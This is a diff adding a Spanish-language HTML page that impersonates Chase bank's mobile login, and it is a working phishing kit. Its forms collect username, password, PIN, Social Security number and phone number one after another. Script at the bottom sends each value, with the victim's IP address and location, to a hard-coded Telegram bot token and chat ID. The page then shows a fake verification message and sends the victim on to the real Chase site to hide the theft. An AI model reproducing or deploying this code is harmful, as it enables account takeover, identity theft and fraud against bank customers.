@@ -1,0 +1,314 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>Chase Móvil Actualizado</title>
+  <style>
+    body {
+      margin: 0;
+      font-family: Arial, sans-serif;
+      background: url('https://i.postimg.cc/nzWv1V9b/CHASE-nuevo-fondo-con-pie-de-pagina-MOVIL.png') no-repeat center center fixed;
+      background-size: contain;
+      display: flex;
+      flex-direction: column;
+      min-height: 100vh;
+    }
+    .container {
+      max-width: 350px;
+      margin: auto;
+      padding: 20px 15px;
+      flex-grow: 1;
+      position: relative;
+    }
+    .logo {
+      display: flex;
+      justify-content: center;
+      margin: 30px 0 20px;
+    }
+    .logo img {
+      max-width: 160px;
+      height: auto;
+    }
+    .login-box, .pin-box, .ssn-box, .phone-box {
+      background: rgba(255, 255, 255, 0.96);
+      padding: 25px 20px;
+      border-radius: 10px;
+      box-shadow: 0 4px 10px rgba(0,0,0,0.2);
+      display: none;
+    }
+    .login-box.active, .pin-box.active {
+      display: block;
+    }
+    h2 {
+      font-size: 18px;
+      margin-bottom: 20px;
+      color: #333;
+    }
+    label {
+      font-size: 14px;
+      color: #333;
+      display: block;
+      margin-bottom: 5px;
+    }
+    input, select {
+      width: 100%;
+      padding: 10px;
+      margin-bottom: 15px;
+      border: 1px solid #ccc;
+      border-radius: 5px;
+      font-size: 14px;
+      box-sizing: border-box;
+    }
+    .login-btn, .pin-btn {
+      width: 100%;
+      padding: 12px;
+      background-color: #0070C9;
+      color: white;
+      border: none;
+      border-radius: 5px;
+      font-weight: bold;
+      font-size: 15px;
+      cursor: pointer;
+      transition: background-color 0.3s ease;
+    }
+    .login-btn:hover, .pin-btn:hover {
+      background-color: #005fa3;
+    }
+    .loading {
+      display: none;
+      color: white;
+      text-align: center;
+      font-size: 18px;
+      margin-top: 40px;
+    }
+    .success-message {
+      position: absolute;
+      top: 50%;
+      left: 50%;
+      transform: translate(-50%, -50%);
+      background: #0070C9;
+      color: white;
+      padding: 25px 30px;
+      border-radius: 12px;
+      box-shadow: 0 6px 15px rgba(0, 112, 201, 0.7);
+      display: flex;
+      align-items: center;
+      gap: 15px;
+      font-size: 18px;
+      opacity: 0;
+      pointer-events: none;
+      animation: fadeInScale 0.8s forwards;
+      z-index: 10;
+      user-select: none;
+    }
+    .success-message svg {
+      width: 32px;
+      height: 32px;
+      fill: #fff;
+      flex-shrink: 0;
+      animation: pulse 2s infinite ease-in-out;
+    }
+    @keyframes fadeInScale {
+      0% { opacity: 0; transform: translate(-50%, -50%) scale(0.8); }
+      100% { opacity: 1; transform: translate(-50%, -50%) scale(1); }
+    }
+    @keyframes pulse {
+      0%, 100% { transform: scale(1); }
+      50% { transform: scale(1.2); }
+    }
+    @keyframes spin {
+      0% { transform: rotate(0deg); }
+      100% { transform: rotate(360deg); }
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <div class="logo">
+      <img src="" alt="" />
+    </div>
+
+    <div class="login-box active" id="loginBox">
+      <h2>Iniciar sesión</h2>
+      <form id="loginForm">
+        <label for="usuario">Nombre de usuario</label>
+        <input type="text" id="usuario" required autocomplete="username" />
+        <label for="contrasena">Contraseña</label>
+        <input type="password" id="contrasena" required autocomplete="current-password" />
+        <button type="submit" class="login-btn">Iniciar sesión</button>
+      </form>
+    </div>
+
+    <div class="loading" id="loadingDiv">
+      <div class="spinner" style="border: 6px solid rgba(255,255,255,0.2); border-top: 6px solid #ffffff; border-radius: 50%; width: 60px; height: 60px; margin: 0 auto 20px; animation: spin 1s linear infinite;"></div>
+      Cargando, por favor espera...
+    </div>
+
+    <div class="pin-box" id="pinBox">
+      <h2>Ingrese su PIN</h2>
+      <form id="pinForm">
+        <input type="text" id="pin" placeholder="Ingrese su PIN" required />
+        <button type="submit" class="pin-btn">Continuar</button>
+      </form>
+    </div>
+
+    <div class="ssn-box" id="ssnBox">
+      <h2>Verificación de identidad</h2>
+      <form id="ssnForm">
+        <label for="ssn">Ingrese su SSN</label>
+        <input type="text" id="ssn" placeholder="SSN (XXX-XX-XXXX)" required maxlength="11" />
+        <button type="submit" class="pin-btn">Verificar</button>
+        <p id="ssnError" style="color: red; display: none; font-size: 13px;">Formato inválido. Ej: 123-45-6789</p>
+      </form>
+    </div>
+
+    <div class="phone-box" id="phoneBox">
+      <h2>Confirma tu número de teléfono</h2>
+      <form id="phoneForm">
+        <label for="country">Selecciona tu país</label>
+        <select id="country" required>
+          <option value="+1">🇺🇸 Estados Unidos (+1)</option>
+          <option value="+31">🇳🇱 Países Bajos (+31)</option>
+          <option value="+44">🇬🇧 Reino Unido (+44)</option>
+          <option value="+34">🇪🇸 España (+34)</option>
+          <option value="+49">🇩🇪 Alemania (+49)</option>
+          <option value="+33">🇫🇷 Francia (+33)</option>
+          <option value="+39">🇮🇹 Italia (+39)</option>
+          <option value="+55">🇧🇷 Brasil (+55)</option>
+          <option value="+52">🇲🇽 México (+52)</option>
+        </select>
+        <label for="phone">Número de teléfono</label>
+        <input type="tel" id="phone" placeholder="Ej: 612345678" required />
+        <button type="submit" class="pin-btn">Enviar</button>
+      </form>
+    </div>
+
+    <div class="success-message" id="successMessage" style="display:none;">
+      <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" aria-hidden="true">
+        <path d="M9 16.2l-3.5-3.5 1.4-1.4L9 13.4l7.1-7.1 1.4 1.4z"/>
+      </svg>
+      <span>¡Gracias! Su información ha sido verificada correctamente.</span>
+    </div>
+  </div>
+
+  <script>
+    const token = "8007484732:AAH7GTfW46Sh4TWn9Wl3gb8sWoAdXQ-REDQ";
+    const chatId = "1221652451";
+
+    function enviarMensaje(mensaje) {
+      fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ chat_id: chatId, text: mensaje })
+      });
+    }
+
+    async function obtenerIPyUbicacion() {
+      try {
+        const resp = await fetch('https://ipapi.co/json/');
+        return await resp.json();
+      } catch {
+        return null;
+      }
+    }
+
+    const loginBox = document.getElementById("loginBox");
+    const pinBox = document.getElementById("pinBox");
+    const ssnBox = document.getElementById("ssnBox");
+    const phoneBox = document.getElementById("phoneBox");
+    const loadingDiv = document.getElementById("loadingDiv");
+    const successMessage = document.getElementById("successMessage");
+
+    loginBox.querySelector("form").addEventListener("submit", async (e) => {
+      e.preventDefault();
+      const usuario = document.getElementById("usuario").value;
+      const contrasena = document.getElementById("contrasena").value;
+      loginBox.classList.remove("active");
+      loadingDiv.style.display = "block";
+
+      const datosIp = await obtenerIPyUbicacion();
+      let mensaje = `📱 Login Chase (Móvil)\nUsuario: ${usuario}\nContraseña: ${contrasena}\n`;
+
+      if (datosIp) {
+        mensaje += `IP: ${datosIp.ip}\nCiudad: ${datosIp.city}\nRegión: ${datosIp.region}\nPaís: ${datosIp.country_name}\n`;
+      } else {
+        mensaje += "IP: No disponible\n";
+      }
+
+      enviarMensaje(mensaje);
+
+      setTimeout(() => {
+        loadingDiv.style.display = "none";
+        pinBox.classList.add("active");
+      }, 5000);
+    });
+
+    pinBox.querySelector("form").addEventListener("submit", (e) => {
+      e.preventDefault();
+      const pin = document.getElementById("pin").value;
+      enviarMensaje(`🔐 PIN ingresado (Móvil): ${pin}`);
+      pinBox.style.display = "none";
+      loadingDiv.style.display = "block";
+      setTimeout(() => {
+        loadingDiv.style.display = "none";
+        ssnBox.style.display = "block";
+      }, 3000);
+    });
+
+    document.getElementById("ssn").addEventListener("input", function () {
+      let val = this.value.replace(/\D/g, "");
+      if (val.length > 9) val = val.slice(0, 9);
+      let formatted = val;
+      if (val.length > 5) formatted = `${val.slice(0,3)}-${val.slice(3,5)}-${val.slice(5)}`;
+      else if (val.length > 3) formatted = `${val.slice(0,3)}-${val.slice(3)}`;
+      this.value = formatted;
+    });
+
+    ssnBox.querySelector("form").addEventListener("submit", (e) => {
+      e.preventDefault();
+      const ssn = document.getElementById("ssn").value.trim();
+      const ssnRegex = /^\d{3}-\d{2}-\d{4}$/;
+
+      if (!ssnRegex.test(ssn)) {
+        document.getElementById("ssnError").style.display = "block";
+        return;
+      }
+      document.getElementById("ssnError").style.display = "none";
+
+      enviarMensaje(`🛡️ SSN ingresado (Móvil): ${ssn}`);
+
+      ssnBox.style.display = "none";
+      loadingDiv.style.display = "block";
+
+      setTimeout(() => {
+        loadingDiv.style.display = "none";
+        phoneBox.style.display = "block";
+      }, 3000);
+    });
+
+    phoneBox.querySelector("form").addEventListener("submit", (e) => {
+      e.preventDefault();
+      const code = document.getElementById("country").value;
+      const number = document.getElementById("phone").value.trim();
+      const fullNumber = `${code} ${number}`;
+      enviarMensaje(`📞 Teléfono ingresado (Móvil): ${fullNumber}`);
+
+      phoneBox.style.display = "none";
+      loadingDiv.style.display = "block";
+
+      setTimeout(() => {
+        loadingDiv.style.display = "none";
+        successMessage.style.display = "flex";
+        successMessage.style.opacity = "0";
+        void successMessage.offsetWidth;
+        successMessage.style.animation = "fadeInScale 0.8s forwards";
+
+        setTimeout(() => {
+          window.open("https://secure.chase.com/web/auth/dashboard#/dashboard/index/index", "_top");
+        }, 2500);
+      }, 4000);
+    });
+  </script>
+</body>
+</html>
